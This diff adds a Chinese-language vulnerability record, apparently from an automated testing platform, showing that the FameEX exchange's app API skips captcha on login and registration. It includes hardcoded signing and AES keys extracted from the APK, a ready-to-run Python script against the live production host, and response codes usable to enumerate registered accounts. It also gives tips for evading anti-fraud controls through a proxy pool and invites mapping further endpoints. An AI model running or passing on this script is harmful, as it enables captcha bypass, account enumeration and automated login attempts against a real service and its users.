@@ -1,0 +1,141 @@
+# FameEX App 网关根路径不强制 Geetest —— 无验证码账号枚举 + 注册发码（与 Web /fe-ex-api 策略不一致）
+
+## 0. 一句话判据
+同一个已签名的登录 payload，**打 App 网关根路径 `/v6/user/login_in` 直接给业务码（10016 未注册 / 10019 进入口令比对），打 Web `/fe-ex-api/v6/user/login_in` 一律 10003110「Sliding verification failed」** —— 差异只能来自路径级策略，不是参数写错。
+
+## 1. 前置条件
+1. 能从官方下载页拿到 APK 并静态分析（无需 root、无需真机）。验证版本：FameEX_online v1.6.3。
+2. 签名材料（硬编码，APK 与 Web bundle 里一致，可互换）：
+   - `app_key = 3h6j9m2q5t8w1z4c7f0k3n6p9s2v5y8b1e`
+3. 加密材料：
+   - AES-128-ECB，key = `Bw7Fx3Gy9Hz5Jk2M`，PKCS7
+   - 密文入参 = `base64( AES("<值>" + "|" + <毫秒时间戳>) )`，**时间戳与 X-Time 用同一个**
+4. 任意可控邮箱（用于证明 oracle 与发码，不需要能收信也能验证 oracle）。
+5. 出口：平台代理池；串行 ≥2s，避免被前置风控改写响应（延迟/挑战页会导致假阴性）。
+
+## 2. 签名头规则（最容易踩坑的一步）
+```
+X-Time: <毫秒时间戳>
+X-Sign: UPPER( MD5( "X-Time=<ms>&" + "&".join(按字母序的参数名) + "&app_key=3h6j9m2q5t8w1z4c7f0k3n6p9s2v5y8b1e" ) )
+Exchange-Client: app
+Content-Type: application/json
+```
+- **只签名参数名，不签参数值** —— 值随便改签名都不变。
+- 值为 `null` 的参数（如 `nc`、`countryCode`）**参数名也必须参与签名**。
+- 大小写：UPPER(MD5)。
+- App 侧用 `Exchange-Client: app`；Web 侧同算法但用 `Exchange-Client: pc` + `Origin: https://www.fameex.com`。
+
+## 3. 复现脚本（最小可用）
+```python
+import base64, hashlib, json, time, requests
+from Crypto.Cipher import AES
+
+APP_KEY = "3h6j9m2q5t8w1z4c7f0k3n6p9s2v5y8b1e"
+AES_KEY = b"Bw7Fx3Gy9Hz5Jk2M"
+BASE    = "https://appapi.fameex.com"
+
+def enc(v, ms):
+    raw = f"{v}|{ms}".encode()
+    pad = 16 - len(raw) % 16
+    ct  = AES.new(AES_KEY, AES.MODE_ECB).encrypt(raw + bytes([pad]) * pad)
+    return base64.b64encode(ct).decode()
+
+def sign(names, ms):
+    s = "X-Time=%d&" % ms + "&".join(sorted(names)) + "&app_key=" + APP_KEY
+    return hashlib.md5(s.encode()).hexdigest().upper()
+
+def post(path, body):
+    ms = int(time.time() * 1000)
+    h = {"X-Time": str(ms), "X-Sign": sign(body.keys(), ms),
+         "Exchange-Client": "app", "Content-Type": "application/json"}
+    r = requests.post(BASE + path, headers=h, data=json.dumps(body), timeout=15)
+    return r.status_code, r.text
+
+ms = int(time.time() * 1000)
+# ① 登录面：完全不带 geetest_*
+print(post("/v6/user/login_in", {
+    "mobileNumber": enc("<probe_email_or_phone>", ms),
+    "loginPword":   enc("WrongPass!123", ms),
+    "verificationType": "2", "token": True, "nc": None, "countryCode": None,
+}))
+# ② 注册发码面
+print(post("/v1/user/reg_email_chk_info", {
+    "email": enc("<probe_email>", ms), "verificationType": "2", "token": True,
+}))
+```
+> 注意：`enc()` 的 ms 需与签名用的 X-Time 一致；实际脚本里每次请求重新取 ms 并同时用于两处。
+
+## 4. 原始请求与判据
+
+### 4.1 App 网关：登录接口无验证码闸门（同时是账号枚举 oracle）
+```http
+POST /v6/user/login_in HTTP/2
+Host: appapi.fameex.com
+X-Time: <ms>
+X-Sign: <UPPER(MD5("X-Time=<ms>&countryCode&loginPword&mobileNumber&nc&token&verificationType&app_key=<app_key>"))>
+Exchange-Client: app
+Content-Type: application/json
+
+{"mobileNumber":"<b64 AES('probe@example.com|<ms>')>","loginPword":"<b64 AES('WrongPass!123|<ms>')>","verificationType":"2","token":true,"nc":null,"countryCode":null}
+```
+```
+200 {"code":"10016","msg":"This account is not registered.","data":null,"message":null,"succ":false}
+```
+判读：
+| code | 含义 |
+|---|---|
+| 10016 | 账号**未注册**（oracle 的负样本） |
+| 10019 | 账号**存在**且已进入口令比对（带回 loginFailNum） |
+| 10003110 | 被 Geetest 拦（这条路径上不该出现；出现说明打错了宿主/前缀） |
+
+### 4.2 对照组：Web 端同 payload 强制 Geetest
+```http
+POST /fe-ex-api/v6/user/login_in HTTP/2
+Host: webapi.fameex.com
+（X-Time/X-Sign/Exchange-Client 同上）
+（body 完全相同，无 geetest_*）
+```
+```
+200 {"code":"10003110","msg":"Sliding verification failed","data":null,"message":null,"succ":false}
+```
+→ 证明 4.1 的放行是 App 网关路径策略缺口，而非参数/签名错误。
+
+### 4.3 App 网关：注册发码接口无验证码即签发确定性 token
+```http
+POST /v1/user/reg_email_chk_info HTTP/2
+Host: appapi.fameex.com
+X-Time / X-Sign / Exchange-Client 同上
+
+{"email":"<b64 AES('probe@example.com|<ms>')>","verificationType":"2","token":true}
+```
+```
+200 {"code":"0","msg":"suc","data":{"token":"register_app_probe@example.com"},"message":null,"succ":true}
+```
+判读：`data.token` 为 `register_app_<明文邮箱>`，**确定可预测**，可直接串到后续注册流程；同一 payload 走 `webapi.fameex.com/fe-ex-api/v1/user/reg_email_chk_info` → 10003110。
+
+### 4.4 影响上限：邮箱验证码仍强制（用来定级，不要过度声称）
+```http
+POST /v1/user/reg_email_confirm
+{"token":"register_app_probe@example.com","emailCode":"000000"}
+```
+```
+200 {"code":"10022","msg":"Verification code failed"}
+```
+`/v1/user/set_email_password` 同样 10022 → 无法无验证建号。故本漏洞的现实影响 = 验证码绕过 + 账号枚举 + 自动化发起登录尝试/注册发码，**medium**。
+
+## 5. 失败时的常见原因
+- **10003110**：打到了 Web 宿主/带 `/fe-ex-api` 前缀，或 body 里残留 `geetest_*` 字段 —— 换回 `appapi.fameex.com` 根路径。
+- **签名错误 / 401**：X-Time 与签名用的 ms 不一致；参数名未按字母序；漏掉值为 null 的参数名；app_key 少字符；Content-Type 不是 application/json。
+- **解密失败 / 参数非法**：AES 用成了 CBC、未 PKCS7 padding，或密文里的 ms 与 X-Time 不同步。
+- **间歇性 403 / 挑战页 / 响应被改写**：间隔 <2s、并发、出口 IP 被风控；改串行并核对响应体是否为真正的 JSON。
+- **恒回 10016**：邮箱在平台侧确实未注册（正常），换一个已注册的对照标识做正样本。
+
+## 6. 边界与延伸
+- 本条目只覆盖「App 网关根路径不强制 Geetest」这一层；**Web 侧 OAuth 链的 checkAccount / joinAddAccount 绕过是另一回事**，见同产品条目 `fameex-oauth-绑定链-checkaccount-匿名账号-provider-枚举-joinaddacco`（id 15010）—— 两者机制不同（那边靠省略 `verificationType` 字段，这边是整条路径不装配）。
+- 该口径同时暴露 App 侧数百条业务接口面，它们**不受 Web `/fe-ex-api` 白名单约束**；拿到签名/加密材料后可逐个做未授权面测绘（注意只读、低频）。
+- 未测：`verificationType` 取 "1"/空串的行为；其它 App 根路径接口是否同样缺失验证码闸门（如短信发码、找回密码）；10019 的 loginFailNum 上限与锁定策略在 App 网关上是否与 Web 一致。
+
+## 7. 溯源
+- task#14 / finding_id=122（verdict=verified，status=confirmed）。
+- 2026-11-18 01:26–01:35 UTC，平台执行机 curl + 自写 python3 requests 签名脚本，工作目录 `/opt/artex/data/tasks/14/i1835`，出口经平台代理池 25300。
+- APK 来源：官方下载页 `https://s3a.fameexbtc.com/apk/FameEX_online_v1.6.3.apk`。
